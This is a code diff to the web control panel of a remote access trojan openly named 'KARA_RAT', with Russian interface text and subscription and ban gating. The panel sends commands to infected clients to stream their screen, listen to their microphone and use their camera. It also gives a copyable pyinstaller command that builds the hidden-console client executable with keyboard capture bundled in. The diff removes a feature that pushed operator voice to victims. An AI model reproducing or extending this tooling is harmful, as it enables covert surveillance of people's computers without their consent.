@@ -159,7 +159,6 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
     <div class="center-toolbar glass">
       <button class="btn-sm active" id="btn-admin" onclick="toggleBtn(this, 'admin')">Управление ВКЛ</button>
       <button class="btn-sm" id="micBtn" onclick="toggleMic(this)">🎤 Слушать ВЫКЛ</button>
-      <button class="btn-sm" id="voiceBtn" onclick="toggleVoice(this)">🎙️ Говорить ВЫКЛ</button>
       <button class="btn-sm" id="btn-sound" onclick="toggleBtn(this, 'sound')">🔊 Звук ПК ВЫКЛ</button>
       <button class="btn-sm" id="btn-cam" onclick="toggleCam(this)">📷 Камера</button>
       <div style="width: 1px; height: 16px; background: var(--border); margin: 0 4px;"></div>
@@ -274,8 +273,8 @@ fieldset label input,fieldset label select{flex:1;min-width:120px;padding:8px 12
           5. Введи команду сборки:<br>
           
           <div style="display:flex; gap:8px; align-items:center; margin:6px 0;">
-            <div class="log-panel" style="flex:1; padding:8px; color:#fff; font-size:11px;">pyinstaller --noconfirm --onefile --noconsole --collect-all cv2 --collect-all numpy --collect-all mss --collect-all websockets --collect-all sounddevice --collect-all pycaw --collect-all PIL --collect-all scipy --hidden-import=tkinter --hidden-import=keyboard --name "KARA_RAT" client.py</div>
-            <button class="xp-btn" onclick="navigator.clipboard.writeText('pyinstaller --noconfirm --onefile --noconsole --collect-all cv2 --collect-all numpy --collect-all mss --collect-all websockets --collect-all sounddevice --collect-all pycaw --collect-all PIL --collect-all scipy --hidden-import=tkinter --hidden-import=keyboard --name &quot;KARA_RAT&quot; client.py'); alert('Скопировано!');" style="padding:8px 12px;">Копировать</button>
+            <div class="log-panel" style="flex:1; padding:8px; color:#fff; font-size:11px;">pyinstaller --noconfirm --onefile --noconsole --collect-all cv2 --collect-all numpy --collect-all mss --collect-all websockets --collect-all _sounddevice_data --collect-all pycaw --collect-all PIL --collect-all scipy --hidden-import=tkinter --hidden-import=keyboard --name "KARA_RAT" client.py</div>
+            <button class="xp-btn" onclick="navigator.clipboard.writeText('pyinstaller --noconfirm --onefile --noconsole --collect-all cv2 --collect-all numpy --collect-all mss --collect-all websockets --collect-all _sounddevice_data --collect-all pycaw --collect-all PIL --collect-all scipy --hidden-import=tkinter --hidden-import=keyboard --name &quot;KARA_RAT&quot; client.py'); alert('Скопировано!');" style="padding:8px 12px;">Копировать</button>
           </div>
 
           6. Готовый .exe файл появится в папке <b>dist</b>.
@@ -554,9 +553,6 @@ var meRole = 'user';
 var lastClientsData = [];
 var audioCtx = null;
 var isMicPlaying = false;
-var isVoiceSpeaking = false;
-var voiceStream = null;
-var voiceProcessor = null;
 var zTop = 10;
 var selectedProcPid = null;
 var lastFrameTime = 0, frameCount = 0, currentFps = 0;
@@ -720,7 +716,6 @@ function connectWs(){
     
     ws.onopen = function(){
       if (status) { status.innerText = 'Online'; status.style.color = 'var(--green)'; }
-      // [FIX] — пинг каждые 25 сек, чтобы Render не убивал idle WS
       if (pingTimer) clearInterval(pingTimer);
       pingTimer = setInterval(function(){
         if (ws && ws.readyState === WebSocket.OPEN) {
@@ -944,7 +939,6 @@ window.toggleCam = function(btn) {
 
 window.startStream = function(){
   if (!currentClient) return;
-  // 1280px, jpeg 65, 35 fps — баланс качество/задержка
   wsSend({ action:'command', client_id:currentClient, cmd:'stream 35 65 1280' });
 };
 window.stopStream = function(){
@@ -971,48 +965,6 @@ window.toggleMic = function(btn){
     wsSend({ action:'command', client_id:currentClient, cmd:'start_mic' });
     if (btn) { btn.classList.add('active'); btn.innerText = '🎤 Слушать ВКЛ'; }
     console.log('[MIC] started, waiting for chunks...');
-  }
-};
-
-window.toggleVoice = async function(btn) {
-  if (!requireClient()) return;
-  if (isVoiceSpeaking) {
-    isVoiceSpeaking = false;
-    if (voiceStream) { voiceStream.getTracks().forEach(track => track.stop()); voiceStream = null; }
-    if (voiceProcessor) { voiceProcessor.disconnect(); voiceProcessor = null; }
-    wsSend({ action:'command', client_id:currentClient, cmd:'stop_voice' });
-    if (btn) { btn.classList.remove('active'); btn.innerText = '🎙️ Говорить ВЫКЛ'; }
-  } else {
-    try {
-      voiceStream = await navigator.mediaDevices.getUserMedia({ audio: true });
-      wsSend({ action:'command', client_id:currentClient, cmd:'start_voice' });
-      
-      const audioCtxSend = new (window.AudioContext || window.webkitAudioContext)();
-      const source = audioCtxSend.createMediaStreamSource(voiceStream);
-      const bufferSize = 4096;
-      voiceProcessor = audioCtxSend.createScriptProcessor(bufferSize, 1, 1);
-      
-      voiceProcessor.onaudioprocess = function(e) {
-        if (!isVoiceSpeaking || !ws || ws.readyState !== WebSocket.OPEN) return;
-        const inputData = e.inputBuffer.getChannelData(0);
-        const pcm16 = new Int16Array(inputData.length);
-        for (let i = 0; i < inputData.length; i++) {
-          let s = Math.max(-1, Math.min(1, inputData[i]));
-          pcm16[i] = s < 0 ? s * 0x8000 : s * 0x7FFF;
-        }
-        const buffer = new Uint8Array(pcm16.buffer);
-        const payload = new Uint8Array(6 + buffer.length);
-        payload.set([86, 79, 73, 67, 69, 58]);
-        payload.set(buffer, 6);
-        ws.send(payload);
-      };
-      
-      source.connect(voiceProcessor);
-      voiceProcessor.connect(audioCtxSend.destination);
-      
-      isVoiceSpeaking = true;
-      if (btn) { btn.classList.add('active'); btn.innerText = '🎙️ Говорить ВКЛ'; }
-    } catch(e) { alert('Не удалось получить доступ к микрофону: ' + e.message); }
   }
 };
 
@@ -1354,7 +1306,6 @@ window.closeNewThreadModal = function(){ var m = $('newThreadModal'); if (m) m.s
     setText('pSub', me.expires_at ? new Date(me.expires_at).toLocaleDateString() : 'Lifetime');
     setText('headerUsername', meUsername);
 
-    // [FIX] — блокировка UI без подписки / при бане
     if (me.no_subscription || me.banned) {
       document.body.innerHTML = '';
       var msg = me.banned ? 'Аккаунт заблокирован.' : 'Подписка истекла или отсутствует.';
